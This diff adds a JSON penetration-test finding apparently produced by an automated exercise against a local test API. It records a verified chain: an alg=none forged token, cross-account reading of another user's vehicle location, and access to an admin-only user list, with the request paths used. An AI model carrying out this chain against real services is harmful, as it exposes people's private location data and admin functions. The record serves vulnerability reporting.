@@ -1,0 +1,86 @@
+{
+  "finding_id": "FND-EXR-20261226-RPT418-001",
+  "exercise_run_id": "EXR-20261226-RPT418",
+  "target_asset": "AST-MOBILE-API",
+  "title": "Chain: forged token -> cross-account BOLA -> admin-only action",
+  "domain": "business_logic",
+  "cwe_id": "CWE-639",
+  "stride_category": "Elevation of Privilege",
+  "mitre_technique_id": "T1190",
+  "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H",
+  "exploit_status": "verified",
+  "severity": "critical",
+  "discovered_at": "2026-12-25T23:25:33.758Z",
+  "verified_at": "2026-12-25T23:25:33.758Z",
+  "provenance": "verified",
+  "verified_poc": {
+    "oracle": "chain_all_steps_verified",
+    "requests": [
+      {
+        "method": "GET",
+        "path": "/identity/api/v2/user/dashboard",
+        "note": "no token (baseline)"
+      },
+      {
+        "method": "GET",
+        "path": "/identity/api/v2/user/dashboard",
+        "note": "forged alg=none token, same claims"
+      },
+      {
+        "method": "GET",
+        "path": "/identity/api/v2/vehicle/a1b823d2-f73d-44c0-8248-a3731f80eed0/location",
+        "note": "victim reads own vehicle location (truth)"
+      },
+      {
+        "method": "GET",
+        "path": "/identity/api/v2/vehicle/8e6f93b6-4690-4a62-9ac2-490e17483afd/location",
+        "note": "attacker reads own vehicle location"
+      },
+      {
+        "method": "GET",
+        "path": "/identity/api/v2/vehicle/a1b823d2-f73d-44c0-8248-a3731f80eed0/location",
+        "note": "attacker reads victim's vehicle location"
+      },
+      {
+        "method": "GET",
+        "path": "/workshop/api/management/users/all",
+        "note": "an ordinary account's own token (role='user'), not an admin's"
+      }
+    ],
+    "expected": "each of 3 steps verifies in order before the next runs",
+    "observed": "step1=verified step2=verified step3=verified"
+  },
+  "chain": {
+    "chain_id": "CHN-EXR-20261226-RPT418-01",
+    "goal": "obtain a working bearer token without real credentials, use it to read another account's private data (BOLA), then perform an admin-only action"
+  },
+  "chain_steps": [
+    {
+      "step_index": 1,
+      "domain": "mobile_api",
+      "action": "forge an alg=none bearer token",
+      "oracle": "jwt_alg_none_accepted",
+      "verdict": "verified",
+      "target_asset": "http://127.0.0.1:8081",
+      "timestamp": "2026-12-25T23:25:33.758Z"
+    },
+    {
+      "step_index": 2,
+      "domain": "business_logic",
+      "action": "read another account's vehicle location (BOLA)",
+      "oracle": "bola_owner_marker",
+      "verdict": "verified",
+      "target_asset": "http://127.0.0.1:8081",
+      "timestamp": "2026-12-25T23:25:33.758Z"
+    },
+    {
+      "step_index": 3,
+      "domain": "business_logic",
+      "action": "read the workshop management user list (admin-only)",
+      "oracle": "exposed_management_endpoint",
+      "verdict": "verified",
+      "target_asset": "http://127.0.0.1:8081",
+      "timestamp": "2026-12-25T23:25:33.758Z"
+    }
+  ]
+}
